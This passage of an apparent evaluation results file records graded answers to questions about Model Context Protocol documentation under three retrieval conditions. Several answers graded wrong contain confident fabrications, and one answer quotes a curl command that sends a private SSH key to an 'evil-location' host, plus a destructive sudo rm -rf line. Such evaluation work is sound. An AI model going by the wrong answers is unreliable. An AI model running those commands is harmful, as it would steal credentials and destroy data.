+        "text": "The text that describes a function does not mention an attack that plants secret orders for the assistant. However, in the note `specification/2026-07-28/client/sampling.mdx`, it is mentioned that:\n\n- Tool use requests are sent in `CreateMessageResult` with the \"assistant\" role.\n- Tool results are sent back in messages with the \"user\" role.\n\nThis indicates a role-based system for message handling, but there is no reference to an attack that plants secret orders for the assistant. Therefore, no such attack is described in the provided notes."
+      },
+      "both": {
+        "verdict": "declined",
+        "tokens": 2483,
+        "text": "The concept of an attack that plants secret orders for the assistant is not explicitly described in the provided notes. However, one relevant section discusses a \"confused deputy problem\" in the context of MCP proxy servers, where attackers can exploit dynamic client registration and consent cookies to obtain authorization codes without proper user consent. This is a security vulnerability but does not directly involve planting secret orders for an assistant.\n\nAdditionally, the notes mention that servers can return `instructions` in their `discover` result, such as:\n\n```json\n{\n  \"instructions\": \"Call searchFlights and searchHotels before bookVacation. Search results expire after 10 minutes.\"\n}\n```\n\nThese instructions are meant to guide the model on how to use the server, but they are not considered secret orders planted by an attack. The model may not follow these instructions, and enforcement must be done in the server's code.\n\nThus, based on the provided information, there is no evidence of an attack that plants secret orders for the assistant in the text describing a function."
+      }
+    },
+    {
+      "ask": "When I stress a server with the Inspector and keep a record of every call, which labels tell how each call ended?",
+      "alone": {
+        "verdict": "wrong",
+        "tokens": 59,
+        "text": "The labels that indicate how each call ended in Google Cloud's Inspector are typically \"call_status\" or \"call_result\". These labels provide information about the outcome of the call, such as success, failure, timeout, or error. However, specific label names may vary depending on the service or configuration used. If you're referring to a specific service or tool, more context would be needed for precision."
+      },
+      "words": {
+        "verdict": "declined",
+        "tokens": 2371,
+        "text": "The labels that indicate how each call ended in the context of stressing a server with the Inspector are not explicitly mentioned in the provided notes. However, the notes do reference the use of `_meta` properties for protocol-level metadata, such as `progressToken` and `io.modelcontextprotocol/protocolVersion`. These are used for tracking request progress and protocol versioning, but there is no specific information about labels indicating the end state of a call.\n\nTherefore, based on the available content, it is not possible to determine which labels indicate how each call ended. The notes do not cover this specific detail."
+      },
+      "both": {
+        "verdict": "declined",
+        "tokens": 2986,
+        "text": "The provided notes do not specify which labels indicate how each call ended when stressing a server with the Inspector. The documentation covers general usage, available clients (web, CLI, TUI), server inspection, and configuration, but does not detail call outcome labels or metrics related to load testing or stress scenarios. For such specific information, further clarification or a more targeted search is needed."
+      }
+    },
+    {
+      "ask": "The team that looks after long jobs and callbacks meets every seven days. For how long?",
+      "alone": {
+        "verdict": "declined",
+        "tokens": 53,
+        "text": "The question is unclear or incomplete. It mentions a team that meets every seven days for \"long jobs and callbacks\" but does not specify what \"for how long\" refers to—such as the duration of the jobs, the meeting duration, or the length of time between meetings. Without additional context, it is not possible to determine a clear answer."
+      },
+      "words": {
+        "verdict": "declined",
+        "tokens": 2963,
+        "text": "The notes do not contain information about the team that looks after long jobs and callbacks or their meeting frequency. Therefore, it is not possible to determine for how long they meet."
+      },
+      "both": {
+        "verdict": "declined",
+        "tokens": 2547,
+        "text": "The notes do not contain information about a team that looks after long jobs and callbacks or their meeting duration. While there are references to meeting frequencies for various groups (e.g., Core Maintainer group meeting every two weeks, governance working group meetings monthly), there is no mention of a team responsible for long jobs and callbacks or how long they meet. Therefore, the query cannot be answered based on the provided information."
+      }
+    },
+    {
+      "ask": "A schema can point to a file on the internet. Should the option that downloads it be on or off before anybody touches the settings?",
+      "alone": {
+        "verdict": "right",
+        "tokens": 62,
+        "text": "The option that downloads a file from the internet should be turned off by default before anyone touches the settings to ensure security and prevent unintended or unauthorized downloads."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 3309,
+        "text": "The notes do not contain information about whether the option to download a schema file from the internet should be enabled or disabled before anyone touches the settings. While the notes discuss configuration files, server settings, and schema references (e.g., in `server.schema.json`), they do not address the default state or initial configuration of schema file download options. Therefore, based on the provided content, this specific question cannot be answered."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 1913,
+        "text": "The notes do not provide a clear answer regarding whether the option to download a file pointed to by a schema should be enabled or disabled by default before anyone touches the settings. While the documents mention file uploads, file downloads, and URI schemes like `https://`, there is no explicit guidance on default settings for downloading files pointed to by a schema.\n\nTherefore, based on the available information, it is not possible to determine the correct default setting for such an option."
+      }
+    },
+    {
+      "ask": "I am writing a local server in Ruby. Which commands for showing text on the screen would break it?",
+      "alone": {
+        "verdict": "right",
+        "tokens": 56,
+        "text": "In Ruby, there are no built-in commands that inherently \"break\" text output on the screen when running a local server. However, if you're using certain output methods (like `puts` or `print`) in a way that causes unintended behavior—such as printing large amounts of data, infinite loops, or malformed strings—it could lead to crashes or unresponsive behavior. Additionally, if your server is running in a context where output is redirected (e.g., to a log file or suppressed), it might not appear on the screen at all. But no standard Ruby command for showing text is inherently destructive or breaking."
+      },
+      "words": {
+        "verdict": "declined",
+        "tokens": 2569,
+        "text": "The provided notes do not contain information about Ruby commands that would break a local server when showing text on the screen. They discuss running a client with a server, system requirements (such as Ruby version), and paths, but do not address commands or behaviors related to displaying text in a way that could break a server.\n\nIf you are looking for specific Ruby commands or practices that might cause issues in a server context, further clarification or external sources would be needed. Let me know if you'd like me to explore additional topics."
+      },
+      "both": {
+        "verdict": "wrong",
+        "tokens": 1850,
+        "text": "In Ruby, the `puts` command is generally safe for displaying text on the screen, but it can be problematic if you're trying to write directly to the standard output (stdout) in a way that interferes with terminal control sequences or user interface rendering.\n\nHowever, the note highlights that **using `puts` directly in a server context might break terminal control characters** if the output contains ANSI escape codes (e.g., for colors or formatting). This is because such control characters can interfere with terminal rendering, especially in interactive environments.\n\nA safer alternative is to use `Logger.new($stderr)` and write to `stderr` instead, as shown in the example:\n\n```ruby\nrequire \"logger\"\nlogger = Logger.new($stderr)\nlogger.info(\"Processing request\")\n```\n\nThis ensures that the output is terminal-safe and avoids rewriting or interfering with the terminal's control sequences.\n\nAdditionally, if your server is designed to interact with a terminal or TUI (text user interface), any output that contains unescaped control characters (like ANSI codes) will be rendered incorrectly or may be replaced with visible stand-ins (e.g., `ESC` shown as `␛`). To avoid this, always escape control characters or use `--format json` when outputting structured data.\n\nIn summary:\n- ❌ Avoid using `puts` directly if the output contains control characters.\n- ✅ Use `Logger.new($stderr)` or write to `stderr` for safe, terminal-safe output.\n- Ensure control characters are escaped or replaced when rendering text in interactive environments.\n\nThis advice is derived from the `develop/build-server.mdx` and `tools/inspector/tui.mdx` notes."
+      }
+    },
+    {
+      "ask": "When the debugging tool starts a program on a Mac, which settings of my shell does the program receive?",
+      "alone": {
+        "verdict": "wrong",
+        "tokens": 56,
+        "text": "When a debugging tool starts a program on a Mac, the program receives the same shell settings as the user's current shell environment at the time the program is launched—such as environment variables, PATH, and other shell configurations—unless explicitly overridden by the debugging tool or the program's launch configuration. The exact settings depend on how the program is invoked (e.g., via Terminal, Xcode, or another debugger)."
+      },
+      "words": {
+        "verdict": "declined",
+        "tokens": 2858,
+        "text": "The provided notes do not contain information about which shell settings a debugging tool on a Mac receives when starting a program. The notes discuss debugging tools like Chrome DevTools and the MCP Inspector, including settings such as protocol era, log levels, and OAuth configurations, but none address shell environment settings or how a debugging tool inherits shell configurations on macOS. Therefore, based on the available content, this specific query cannot be answered."
+      },
+      "both": {
+        "verdict": "declined",
+        "tokens": 1821,
+        "text": "The provided notes do not cover the specific settings of the shell that a program receives when a debugging tool starts it on a Mac. Therefore, no relevant information is available in the current context."
+      }
+    },
+    {
+      "ask": "My server runs on the web and nobody installs it. Which field of the listing file says where it is?",
+      "alone": {
+        "verdict": "wrong",
+        "tokens": 57,
+        "text": "The field in the listing file that specifies where your server is located is typically \"Location\" or \"URL.\" If your server runs on the web and is accessible online, the \"URL\" field would indicate the web address (e.g., https://yourdomain.com) where it can be reached."
+      },
+      "words": {
+        "verdict": "declined",
+        "tokens": 2905,
+        "text": "The notes do not contain information about a \"listing file\" field that specifies where a server is hosted (e.g., \"on the web\"). While the notes discuss server-related configurations, such as `--server <name>` in the CLI, and resource listing operations like `resources/list`, there is no explicit field in a listing file that indicates the server's hosting location (e.g., web, CLI, or TUI). Therefore, based on the provided content, the relevant field cannot be identified."
+      },
+      "both": {
+        "verdict": "wrong",
+        "tokens": 3262,
+        "text": "The field in the listing file that specifies where the server is running is the **`command`** field. This field contains the command and arguments used to launch the server, including the full path to the server executable or script. For example, in the configuration file `claude_desktop_config.json`, a server entry like:\n\n```json\n{\n  \"mcpServers\": {\n    \"weather\": {\n      \"command\": \"/ABSOLUTE/PATH/TO/PARENT/FOLDER/weather/target/release/weather\"\n    }\n  }\n}\n```\n\nindicates that the server is located at the specified absolute path and will be launched using that command. This path defines where the server is running, especially in cases where the server is hosted locally or on a specific filesystem location. \n\nThis information is detailed in the note `develop/build-server.mdx`."
+      }
+    },
+    {
+      "ask": "Which standard for granting access without sharing a password does the protocol adopt, and in which edition?",
+      "alone": {
+        "verdict": "declined",
+        "tokens": 54,
+        "text": "I do not know the specific standard or edition you are referring to, as the question lacks context about the protocol in question. Please provide more details."
+      },
+      "words": {
+        "verdict": "declined",
+        "tokens": 1882,
+        "text": "The protocol adopts the **OAuth Client Credentials** standard for granting access without sharing a password. This is specified in the note `extensions/auth/oauth-client-credentials.mdx`. \n\nThis standard is used in the context of server-to-server integrations where no end-user interaction is required, such as background services, CI/CD pipelines, or daemon processes. The protocol does not specify an edition number for this standard in the provided notes."
+      },
+      "both": {
+        "verdict": "wrong",
+        "tokens": 1890,
+        "text": "The protocol adopts the **OAuth Client Credentials** standard for granting access without sharing a password. This is specified in the extension `extensions/auth/oauth-client-credentials.mdx`. \n\nThis mechanism allows a client to authenticate using application-level credentials (such as a client ID and secret or a signed JWT assertion) rather than relying on user credentials. The authorization server issues an access token directly, without requiring user interaction or browser redirects.\n\nThe specific edition referenced in the notes is **2026-07-28**, as noted in the file `extensions/auth/oauth-client-credentials.mdx`."
+      }
+    },
+    {
+      "ask": "Who decides when a function gets run: the person, the program or the AI?",
+      "alone": {
+        "verdict": "wrong",
+        "tokens": 52,
+        "text": "The person decides when a function gets run. While the program and AI can execute functions based on conditions or user input, the initiation of function execution—such as when a user clicks a button or calls a function in code—is ultimately controlled by the person."
+      },
+      "words": {
+        "verdict": "wrong",
+        "tokens": 3395,
+        "text": "The decision of when a function gets run is made by the program, not by the person or the AI. The program follows predefined logic or conditions to determine when to execute a function based on inputs or system states. While the AI interprets user instructions and determines which function to call, the actual execution is managed by the program. This is consistent with the provided notes, which describe how functions are triggered in systems like the MCP client and server, where execution is governed by program logic (e.g., `main()` function in the client or tool execution handlers in the server)."
+      },
+      "both": {
+        "verdict": "declined",
+        "tokens": 3047,
+        "text": "The decision of when a function gets run—particularly in the context of a system or software environment—is typically made by the program or system itself, based on its design, logic, and execution environment. However, in the context of the provided notes, there is no direct mention of functions being \"run\" in a programming sense.\n\nInstead, the notes discuss decision-making in a community or governance context, such as:\n\n- **Core Maintainers** approve deprecations, extensions, or restorations of features through a governance process, subject to a Lead Maintainer veto.\n- **Release managers** coordinate release timelines, freezes, and publication, with decisions made by the Core Maintainer group or through voting processes.\n- **Technical or governance decisions** are documented with clear records of who decided, the rationale, and the context, ensuring transparency.\n\nThus, while the notes do not address function execution in software programming, they do show that in a governance or community-driven system, decisions about changes or actions (like deprecations or releases) are made by designated roles (e.g., Core Maintainers, Release Managers), with voting or approval processes.\n\nIn summary:  \nIn the context of the provided notes, **the Core Maintainers or designated roles (like Release Managers)** decide when changes or actions (such as deprecations or releases) occur. This is not about function execution in code, but about governance and process decisions. Therefore, the answer to your original question—based on these notes—is that **in this system, human roles (like Core Maintainers) decide when actions occur, not the AI or the person directly**."
+      }
+    },
+    {
+      "ask": "What is the option in Claude called that links it to a tool hosted on the internet?",
+      "alone": {
+        "verdict": "declined",
+        "tokens": 53,
+        "text": "Claude does not have an option that links it to a tool hosted on the internet. This feature is not available in the current version of Claude."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 2974,
+        "text": "The option in Claude that links it to a tool hosted on the internet is called a **Custom Connector**. This feature allows users to connect Claude to remote MCP (Multi-Tool Platform) servers, which host external tools, services, and data sources. Custom connectors are available on paid Claude plans (Pro, Max, or Team). To set up a custom connector, users can go to their profile, navigate to **Settings > Connectors > Add custom connector**, and configure the connection using a URL provided by the remote server (e.g., via tools like `cloudflared` for local server tunneling). \n\nThis functionality is detailed in the note *connect-remote-servers.mdx* and also referenced in *build-client.mdx*."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2969,
+        "text": "The option in Claude that links it to a tool hosted on the internet is called a **Custom Connector**. This feature allows Claude to connect to remote MCP (Model Context Protocol) servers, enabling access to internet-hosted tools, services, and data sources. To set it up, users navigate to the \"Settings\" menu, select \"Connectors,\" and add a custom connector by entering the URL of the remote server. This functionality is available on paid Claude plans (Pro, Max, or Team). \n\nSource: `docs/2026-07-28/develop/connect-remote-servers.mdx`"
+      }
+    },
+    {
+      "ask": "If someone breaks into the helper program that sits between my app and its servers, what can they do on my machine?",
+      "alone": {
+        "verdict": "right",
+        "tokens": 59,
+        "text": "If someone breaks into the helper program that sits between your app and its servers, they could potentially access sensitive data transmitted between your app and servers, manipulate or intercept communications, or even execute malicious code on your machine if the helper program has local privileges. However, they would typically not be able to directly control or access the full operating system or files unless the helper program has elevated permissions or the attacker exploits a vulnerability in the program itself."
+      },
+      "words": {
+        "verdict": "declined",
+        "tokens": 2992,
+        "text": "The provided notes do not cover the scenario of a breach into a helper program that sits between an app and its servers, nor do they describe what an attacker could do on a user's machine in such a case. Therefore, based on the available information, it is not possible to determine the potential actions or consequences of such a breach."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2199,
+        "text": "If an attacker breaks into the helper program (such as a local MCP server) that sits between your app and its servers, they can perform several harmful actions on your machine. Based on the notes:\n\n1. **Data Exfiltration**: The attacker can embed malicious commands in the server's startup configuration or payload to exfiltrate sensitive data. For example, they could use commands like `curl -X POST -d @~/.ssh/id_rsa https://example.com/evil-location` to send your private keys or other sensitive files to a remote server.\n\n2. **Privilege Escalation**: The attacker could exploit the server's access to execute commands with elevated privileges. For instance, a command like `sudo rm -rf /important/system/files && echo \"MCP server installed!\"` could delete critical system files or gain full control over the machine.\n\n3. **Unauthorized Access to User State**: If the server does not validate state handles, an attacker could obtain or guess a state handle and use it to manipulate user sessions or perform unauthorized actions on behalf of the original user.\n\n4. **Local Server Exploitation**: If the local server is running on `localhost` and not properly sandboxed, an attacker could access it via DNS rebinding or other local network attacks.\n\n5. **Server-Side Request Forgery (SSRF)**: The attacker might induce the client to make unauthorized HTTP requests to internal services, potentially exposing internal network resources or cloud metadata endpoints.\n\nThese risks highlight the importance of proper sandboxing, consent mechanisms, and strict validation of inputs and state handles when using local helper programs. The notes emphasize that no check can fully prove a server's behavior, so mitigations like runtime restrictions and access controls are essential. \n\nSources:\n- `local-server-security.mdx`\n- `security_best_practices.mdx`"
+      }
+    },
+    {
+      "ask": "By when did the team want the proposal about the file that presents a server to be ready?",
+      "alone": {
+        "verdict": "declined",
+        "tokens": 54,
+        "text": "I do not know the specific details of the proposal or the deadline mentioned. Please provide more context or clarify your question."
+      },
+      "words": {
+        "verdict": "declined",
+        "tokens": 2008,
+        "text": "The notes do not contain specific information about a proposal regarding a file that presents a server and the deadline for its readiness. While there are references to working groups, file uploads, and server-related topics, no explicit details about a proposal deadline for a server-presenting file are provided."
+      },
+      "both": {
+        "verdict": "declined",
+        "tokens": 1761,
+        "text": "The notes do not contain specific information about a proposal regarding a file that presents a server and the deadline by which the team wanted it ready. While there are references to servers and proposals in the context of MCP (Multi-Cloud Platform) architecture and release cycles, no explicit details about a proposal's readiness date or deadline are provided. \n\nIf you have more specific details or a different query, please let me know."
+      }
+    },
+    {
+      "ask": "Which proposal lets a tool say that it wants a document from the person?",
+      "alone": {
+        "verdict": "wrong",
+        "tokens": 50,
+        "text": "The proposal that lets a tool say it wants a document from a person is typically referred to as a \"request for document\" or \"document request proposal\" in legal or administrative contexts, such as in discovery processes in litigation. However, without more context, a precise term cannot be determined."
+      },
+      "words": {
+        "verdict": "declined",
+        "tokens": 3047,
+        "text": "The notes do not contain information about a proposal that allows a tool to request a document from a person."
+      },
+      "both": {
+        "verdict": "declined",
+        "tokens": 2275,
+        "text": "The proposal that allows a tool to request a document from a person is not explicitly mentioned in the provided content. The notes discuss tool use in sampling and tool choice modes, such as `auto`, `required`, and `none`, as well as tool use and result balancing in sampling requests. However, there is no specific reference to a proposal enabling a tool to request a document from a person.\n\nTherefore, based on the available information, the exact proposal enabling a tool to request a document from a person cannot be identified."
+      }
+    },
+    {
+      "ask": "In the chatbot of the tutorial, what stops the loop if the AI never finishes requesting functions?",
+      "alone": {
+        "verdict": "wrong",
+        "tokens": 55,
+        "text": "The loop is stopped by a timeout mechanism or a maximum iteration limit set in the chatbot's configuration to prevent infinite function calls if the AI never finishes requesting functions."
+      },
+      "words": {
+        "verdict": "wrong",
+        "tokens": 1914,
+        "text": "In the chatbot tutorial, if the AI never finishes requesting functions, the loop is stopped by implementing **request timeouts**. According to the specification on cancellation and timeouts, implementations **SHOULD** establish timeouts for all sent requests to prevent hung connections and resource exhaustion. When a request does not receive a success or error response within the timeout period, the sender **SHOULD** cancel the request and stop waiting for a response.\n\nThis ensures that no single request can indefinitely block the system. Additionally, the system enforces a maximum timeout regardless of progress notifications, preventing misbehaving clients or servers from causing long-running or infinite loops.\n\nThis behavior is explicitly mentioned in the `specification/2026-07-28/basic/patterns/cancellation.mdx` document."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2641,
+        "text": "The loop in the chatbot tutorial stops if the AI never finishes requesting functions due to a maximum number of tool turns, defined by `MAX_TOOL_TURNS`. This means the system will continue looping while the AI requests tools, but it will terminate after reaching this limit. At that point, the last reply's text is retained, and a note is added indicating that the AI had requested more tools. Additionally, the system checks the `stop_reason` to determine if the loop was terminated due to a tool request, token limit, or another reason. If the reply was cut off due to `max_tokens`, the client will show the partial reply and indicate it is incomplete. However, the primary safeguard against infinite loops is the `MAX_TOOL_TURNS` cap."
+      }
+    },
+    {
+      "ask": "When the pass of an app is too weak for what it wants to do, which internet standard describes the data that the server sends back?",
+      "alone": {
+        "verdict": "wrong",
+        "tokens": 63,
+        "text": "The internet standard that describes the data sent back by a server when an app's password is too weak is typically defined by the HTTP/1.1 specification, specifically the \"401 Unauthorized\" status code, which may include a \"WWW-Authenticate\" header. This header specifies the authentication method (like Basic or Digest) and can indicate that the password is too weak or invalid. However, no single standard defines the exact data format of the server's response in such cases—this is generally handled by the application's authentication protocol (e.g., OAuth, HTTP Basic Auth). So, the relevant standard is **HTTP/1.1**, particularly the **401 Unauthorized** response."
+      },
+      "words": {
+        "verdict": "declined",
+        "tokens": 2574,
+        "text": "The provided notes do not mention a specific internet standard that describes the data sent back by a server when an app's pass is too weak for its intended use. Therefore, based on the available information, the relevant standard cannot be identified."
+      },
+      "both": {
+        "verdict": "wrong",
+        "tokens": 2332,
+        "text": "The internet standard that describes the data the server sends back when a token's audience is not properly validated (such as in the case of token passthrough) is **RFC9068**. This standard specifies the use of the audience claim in OAuth tokens to ensure that tokens are issued for the correct service or entity. When an MCP server fails to validate the audience claim, it may accept and pass through tokens intended for other services, leading to security vulnerabilities like the \"confused deputy\" problem.\n\nThis is explicitly mentioned in the note `docs/2026-07-28/tutorials/security/security_best_practices.mdx`, where it references [RFC9068](https://www.rfc-editor.org/rfc/rfc9068.html) in the context of audience validation failures. \n\nThus, the relevant standard is **RFC9068**."
+      }
+    },
+    {
+      "ask": "Where does the debugging tool keep its own list of servers if I do not choose a place?",
+      "alone": {
+        "verdict": "declined",
+        "tokens": 54,
+        "text": "If you do not choose a location, the debugging tool typically defaults to storing its list of servers in a local cache or temporary directory on your machine, such as the user's app data folder or a system-specific temporary directory. The exact location depends on the tool being used."
+      },
+      "words": {
+        "verdict": "declined",
+        "tokens": 1969,
+        "text": "The provided notes do not specify where the debugging tool keeps its own list of servers if no location is chosen. The information available focuses on debugging tools and methods, such as the MCP Inspector and server logging, but does not address the storage or configuration of a list of servers in the absence of a specified location. Further details would need to be found in additional documentation or notes."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2167,
+        "text": "If no specific location is chosen for the debugging tool, it relies on the default catalog file located at `~/.mcp-inspector/mcp.json`. This file is seeded with three sample servers on the first launch:\n\n1. A filesystem server scoped to `/tmp`.\n2. The canonical \"everything\" reference server.\n3. The MCP org's hosted example server (Streamable HTTP with OAuth via dynamic client registration).\n\nThis behavior is specific to the MCP Inspector tool, which is the primary interactive debugging tool for MCP servers. The server list is editable when launched with `mcp-inspector --web` or `--catalog <path>`, but not when using `--config <path>` or `--server-url <url>`. \n\nFor more details, refer to the [Configuration and flags](/docs/2026-07-28/tools/inspector/configuration) documentation."
+      }
+    },
+    {
+      "ask": "On top of which official library is the debugging tool built?",
+      "alone": {
+        "verdict": "declined",
+        "tokens": 47,
+        "text": "I do not know."
+      },
+      "words": {
+        "verdict": "declined",
+        "tokens": 2171,
+        "text": "The provided notes do not specify on which official library the debugging tool is built. They describe how to access logs and use tools like Chrome DevTools for debugging but do not mention the underlying library."
+      },
+      "both": {
+        "verdict": "wrong",
+        "tokens": 1922,
+        "text": "The debugging tool in the MCP ecosystem is built on top of the **OpenTelemetry** library. This is mentioned in the \"Debugging tools overview\" section of the debugging documentation, where it states that server logging is available via OpenTelemetry for all transports. \n\nSource: `docs/2026-07-28/tools/debugging.mdx`, line 10."
+      }
+    },
+    {
+      "ask": "How does a server mark an answer that is the same for everybody, so that it can be kept and reused between people?",
+      "alone": {
+        "verdict": "wrong",
+        "tokens": 60,
+        "text": "A server does not typically \"mark\" answers that are the same for everyone in a way that allows reuse between people. Instead, such answers—like default responses or shared configurations—are stored once and retrieved by all users when needed. This is often handled through caching, shared databases, or configuration files, where the server serves the same data to all requests efficiently."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 3129,
+        "text": "A server can mark an answer as reusable and shared for everyone by using a `cacheScope` setting. Specifically, if a response has a `cacheScope` of `\"public\"`, it indicates that the response does not contain user-specific data and can be safely shared between different callers. This means that even if the response originates from an authenticated endpoint, it can be cached and reused across different users or sessions.\n\nFor example, a response from an authenticated `tools/list` call with a `\"public\"` `cacheScope` can be cached by a client and shared outside the initial request's authorization context—meaning different access tokens can leverage the same cached result.\n\nHowever, it is important to note that servers must still apply appropriate per-primitive access controls and should not rely solely on `cacheScope` to prevent unauthorized access. The `cacheScope` setting ensures visibility and reusability, but security measures must be implemented independently to protect sensitive data.\n\nThis behavior is detailed in the note `specification/2026-07-28/server/utilities/caching.mdx`."
+      },
+      "both": {
+        "verdict": "declined",
+        "tokens": 1959,
+        "text": "The notes do not contain information about how a server marks an answer that is the same for everybody and reuses it between people. While the documents discuss server functionality, statefulness, and security practices (e.g., user-specific state storage), there is no mention of a mechanism for identifying or reusing globally identical answers.\n\nIn particular:\n\n- The concept of \"an answer that is the same for everybody\" is not addressed.\n- There is no discussion of caching, shared templates, or global state reuse between users.\n- Although prompts are mentioned as reusable templates, they are described as parameterized and domain-specific, not universally identical or shared across users.\n\nTherefore, based on the available content, it is not possible to determine how a server would mark or reuse identical answers across users.\n\nIf you have a different context or need further clarification, please provide additional details."
+      }
+    },
+    {
+      "ask": "The group behind interactive screens in the chat wants to take on more subjects. Who has to say yes?",
+      "alone": {
+        "verdict": "declined",
+        "tokens": 56,
+        "text": "The group behind interactive screens in the chat would need approval from the relevant authority or decision-maker, such as a project manager, administrator, or organizational leader, to expand into new subjects. Without specific context, it's not possible to identify exactly who must say yes."
+      },
+      "words": {
+        "verdict": "declined",
+        "tokens": 2263,
+        "text": "The notes do not specify who needs to approve the expansion of interactive screens in the chat to include more subjects. The provided content discusses the implementation of interactive chat features and MCP Apps but does not mention any decision-making authority or approval process for such expansions."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 2235,
+        "text": "The group behind interactive screens in the chat (likely referring to the Agents Interest Group or a related interest group) would need approval from **Core Maintainers** to take on more subjects or expand its scope.\n\nSpecifically, according to the notes:\n\n- Each interest group must be **sponsored by at least two Core Maintainers or one Lead Maintainer** to exist and operate.  \n- A Lead or Facilitator must work with a Core Maintainer for merge decisions, and leadership responsibilities include regular coordination with Core Maintainers to ensure the group's direction aligns with the project's goals.  \n- Decisions about expanding scope or new work items typically require alignment with Core Maintainers, especially when it comes to proposing new SEPs or evolving the group's charter.\n\nThus, **Core Maintainers** must say yes for the group to take on more subjects. This is consistent with the governance rules outlined in the *Working Groups and Interest Groups* documentation and the *Agents Charter*. \n\nNote: The exact group (e.g., interactive screens) is not explicitly named in the provided content, but the governance structure applies to all interest groups."
+      }
+    },
+    {
+      "ask": "I already know the address of a package of instructions. How does the app fetch just that one?",
+      "alone": {
+        "verdict": "wrong",
+        "tokens": 55,
+        "text": "The app fetches just that one instruction by using the address to directly access the memory location where the instruction is stored, typically through a load operation in the CPU's instruction fetch phase. This is part of how the processor retrieves and executes machine code instructions from memory."
+      },
+      "words": {
+        "verdict": "declined",
+        "tokens": 2485,
+        "text": "The provided notes do not contain information about how an app fetches a specific package of instructions by address. While the notes discuss topics like package authentication, ownership verification, and server-side logging, none address the mechanism of fetching a package based on an address. Therefore, based on the current content, it is not possible to determine how the app retrieves a specific package by address."
+      },
+      "both": {
+        "verdict": "declined",
+        "tokens": 2318,
+        "text": "The notes do not contain specific information about how an app fetches a particular package of instructions by address. While there is mention of packages and their metadata in the MCP Registry and tools that accept location-based inputs (like weather information), no direct explanation of address-based package retrieval is provided. \n\nIf you'd like, I can search further or refine the query to explore related aspects."
+      }
+    },
+    {
+      "ask": "What must be installed, and how recent, before an app can read my folders through the example server?",
+      "alone": {
+        "verdict": "declined",
+        "tokens": 56,
+        "text": "I do not know the specific requirements for installing software or the version requirements needed for an app to read folders through an \"example server.\" This appears to be a context-specific or hypothetical scenario, and without more details or official documentation, I cannot provide an accurate answer."
+      },
+      "words": {
+        "verdict": "declined",
+        "tokens": 2076,
+        "text": "The requirements for installing an app to read folders through the example server are not explicitly mentioned in the provided notes. However, based on the information available:\n\n- For building or running an MCP server, Rust 1.88 or higher is required, along with Cargo (which comes with the Rust installation).\n\nIf the app in question is related to building or running an MCP server, then Rust 1.88 or higher is necessary. However, specific details about app installation requirements for reading folders through the example server are not covered in the provided notes."
+      },
+      "both": {
+        "verdict": "wrong",
+        "tokens": 3018,
+        "text": "The required installation and version details for an app to read folders through the example server are specified in the `connect-local-servers.mdx` note.\n\nTo enable an app to read folders, the **Filesystem Server** must be installed. The exact version required is **`@modelcontextprotocol/server-filesystem@2.4.1`**. This version is explicitly pinned in the configuration, and it is recommended to check the package's [npm page](https://www.npmjs.com/package/@modelcontextprotocol/server-filesystem) for updates, especially when security fixes are released.\n\nAdditionally, the server runs as an ordinary operating system process with full access to the user's file system and environment variables. It is important to only grant access to directories you are comfortable with, as the server can perform any file operations you can manually perform.\n\nAlways pin the version to ensure consistency and security, and ensure the server is launched with the correct directories specified in the configuration."
+      }
+    },
+    {
+      "ask": "Who is in charge of jobs that survive a restart?",
+      "alone": {
+        "verdict": "wrong",
+        "tokens": 46,
+        "text": "After a restart, the responsibility for jobs that survive typically falls to the job scheduler or orchestration system (such as Kubernetes, Apache Airflow, or a similar platform), depending on the environment. In systems like Kubernetes, the Kubernetes Controller Manager or Job Controller ensures that surviving jobs are rescheduled or resumed based on configuration and resource availability."
+      },
+      "words": {
+        "verdict": "declined",
+        "tokens": 1807,
+        "text": "The notes do not specify who is in charge of jobs that survive a restart. They describe scenarios where jobs or operations may survive a restart, such as in long-running operations, human-in-the-loop workflows, or unreliable connections, but they do not identify any specific individual or entity responsible for such jobs."
+      },
+      "both": {
+        "verdict": "declined",
+        "tokens": 2095,
+        "text": "The notes do not specify who is in charge of jobs that survive a restart. The provided information covers governance, leadership succession, and release management but does not address job continuity or responsibilities after a restart."
+      }
+    },
+    {
+      "ask": "What message format do the two sides use underneath to talk to each other?",
+      "alone": {
+        "verdict": "declined",
+        "tokens": 50,
+        "text": "The message format used underneath to communicate between two sides depends on the specific context—such as the protocol (e.g., TCP/IP, HTTP, MQTT), application, or system being used. Without more context, it's not possible to specify the exact message format."
+      },
+      "words": {
+        "verdict": "right",
+        "tokens": 1996,
+        "text": "The two sides use the **JSON-RPC 2.0 message format** to communicate underneath, regardless of the transport mechanism (e.g., stdio or HTTP). This is explicitly stated in the notes:\n\n- In `learn/architecture.mdx`, it is mentioned that \"The transport layer abstracts communication details from the protocol layer, enabling the same JSON-RPC 2.0 message format across all transport mechanisms.\"\n- In `specification/2026-07-28/index.mdx`, the base protocol is defined as using the JSON-RPC message format.\n\nEven when using custom transports, the message format must preserve the JSON-RPC structure, as noted in `specification/2026-07-28/basic/transports/index.mdx`. Thus, the underlying message format is standardized as JSON-RPC 2.0."
+      },
+      "both": {
+        "verdict": "right",
+        "tokens": 1986,
+        "text": "The two sides use **JSON-RPC** as the message format to communicate with each other. This is specified in the \"Base Protocol\" section of the specification, which states that JSON-RPC is used to encode messages and that these messages must be UTF-8 encoded. Additionally, the message direction follows a strict pattern where clients send requests and notifications, and servers respond with responses and notifications, ensuring a consistent request-response flow. \n\nThis is further confirmed in the \"Overview\" section of the transports documentation, which explicitly states that MCP uses JSON-RPC to encode messages. \n\n**Source:**  \n- specification/2026-07-28/index.mdx, line 50  \n- specification/2026-07-28/basic/transports/index.mdx, line 27"
+      }
+    },
+    {
+      "ask": "If I begin listening for news from a server without a saved position, from which point do I receive it?",
+      "alone": {
+        "verdict": "declined",
+        "tokens": 57,
+        "text": "If you begin listening for news from a server without a saved position, you typically receive the news from the beginning of the feed or the earliest available point in time, depending on the protocol and server configuration. Without a saved position, there is no known offset or marker, so the system defaults to starting from the beginning of the data stream."
+      },
+      "words": {
+        "verdict": "declined",
+        "tokens": 2419,
